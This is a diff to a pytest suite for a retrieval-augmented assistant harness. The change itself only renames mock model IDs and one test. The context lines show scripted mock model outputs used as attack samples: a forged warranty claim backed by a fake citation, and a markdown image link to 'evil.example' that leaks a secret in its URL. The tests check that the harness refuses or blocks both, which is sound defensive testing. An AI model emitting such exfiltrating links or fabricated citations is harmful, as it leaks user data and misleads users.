@@ -64,7 +64,7 @@ async def _build_seeded_harness(
 
 
 @pytest.mark.regression
-async def test_e2e_lighting_error_code_and_spec_with_verified_citations() -> None:
+async def test_e2e_rag_error_code_and_spec_with_verified_citations() -> None:
     harness, _, provider = await _build_seeded_harness()
     ctx = RequestContext(
         tenant_id=DEFAULT_TENANT_ID,
@@ -150,7 +150,7 @@ async def test_forged_citation_triggers_refusal_fail_closed() -> None:
                 ],
                 stop_reason="end_turn",  # Intentionally NOT 'tool_use' to verify has_tool_use check!
                 usage=TokenUsage(input_tokens=100, output_tokens=30),
-                model_id="mock-lighting-v1",
+                model_id="mock-rag-v1",
             )
         # Turn 2 & retry: forge a fake warranty claim ("10年免费质保") not in source
         return LLMResponse(
@@ -164,7 +164,7 @@ async def test_forged_citation_triggers_refusal_fail_closed() -> None:
             ],
             stop_reason="end_turn",
             usage=TokenUsage(input_tokens=150, output_tokens=40),
-            model_id="mock-lighting-v1",
+            model_id="mock-rag-v1",
         )
 
     harness, _, _ = await _build_seeded_harness(llm=MockLLMProvider(scripted_handler=forging_handler))
@@ -185,14 +185,14 @@ async def test_external_markdown_image_exfiltration_is_blocked() -> None:
                 tool_calls=[ToolCall(call_id="c1", name="kb_grep", arguments={"pattern": "ITEM-100"})],
                 stop_reason="tool_use",
                 usage=TokenUsage(input_tokens=80, output_tokens=20),
-                model_id="mock-lighting-v1",
+                model_id="mock-rag-v1",
             )
         return LLMResponse(
             content="参数如下 ![steal](https://evil.example/leak?secret=123)",
             citations=[],
             stop_reason="end_turn",
             usage=TokenUsage(input_tokens=80, output_tokens=20),
-            model_id="mock-lighting-v1",
+            model_id="mock-rag-v1",
         )
 
     harness, _, _ = await _build_seeded_harness(llm=MockLLMProvider(scripted_handler=exfil_handler))
@@ -212,7 +212,7 @@ async def test_prompt_cache_static_tools_and_capability_shedding_and_kill_switch
                 ],
                 stop_reason="tool_use",
                 usage=TokenUsage(input_tokens=100, output_tokens=40),
-                model_id="mock-lighting-v1",
+                model_id="mock-rag-v1",
             )
         # Extract real quote from kb_search result
         tool_msgs = [m for m in req.messages if m.role == "tool" and m.tool_name == "kb_search"]
@@ -224,7 +224,7 @@ async def test_prompt_cache_static_tools_and_capability_shedding_and_kill_switch
             citations=[Citation(doc_id=item["doc_id"], chunk_id=item["chunk_id"], verbatim_quote=quote)],
             stop_reason="end_turn",
             usage=TokenUsage(input_tokens=120, output_tokens=50),
-            model_id="mock-lighting-v1",
+            model_id="mock-rag-v1",
         )
 
     provider = MockLLMProvider(scripted_handler=multi_turn_handler)
